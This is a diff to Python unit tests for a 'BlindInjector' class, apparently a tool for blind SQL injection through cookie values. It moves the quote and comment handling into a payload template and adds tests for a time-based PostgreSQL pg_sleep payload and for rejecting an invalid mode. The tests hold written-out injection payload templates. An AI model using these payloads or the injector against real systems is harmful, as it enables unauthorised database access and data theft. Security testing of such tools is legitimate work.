@@ -19,8 +19,7 @@ class TestCookieTemplate(unittest.TestCase):
         inj = BlindInjector(
             url="http://x",
             cookie_template="TrackingId=abc{payload}; session=xyz",
-            quote="'",
-            comment="--;",
+            payload_template="' AND ({condition})--;",
         )
         captured = {}
 
@@ -38,12 +37,11 @@ class TestCookieTemplate(unittest.TestCase):
         )
 
     def test_numeric_quote(self):
-        """闭合符留空（数字型注入）时不应残留引号。"""
+        """闭合符写在 payload 模板里，这里验证不带引号的情况。"""
         inj = BlindInjector(
             url="http://x",
             cookie_template="id={payload}",
-            quote="",
-            comment="--;",
+            payload_template=" AND ({condition})--;",
         )
         captured = {}
 
@@ -55,6 +53,26 @@ class TestCookieTemplate(unittest.TestCase):
         inj.ask("1=1")
 
         self.assertEqual(captured["cookie"], "id= AND (1=1)--;")
+
+    def test_sleep_placeholder_replaced(self):
+        """时间模式下 {sleep} 要替换成配置的秒数。"""
+        inj = BlindInjector(
+            url="http://x",
+            cookie_template="c={payload}",
+            payload_template="'||(SELECT CASE WHEN ({condition}) THEN pg_sleep({sleep}) ELSE pg_sleep(0) END)--",
+            sleep_seconds=2.5,
+        )
+        cookie = inj._build_cookie("1=1")
+        self.assertIn("pg_sleep(2.5)", cookie)
+        self.assertIn("CASE WHEN (1=1)", cookie)
+
+    def test_invalid_mode_raises(self):
+        with self.assertRaises(ValueError):
+            BlindInjector(
+                url="http://x",
+                cookie_template="c={payload}",
+                mode="whatever",
+            )
 
 
 if __name__ == "__main__":
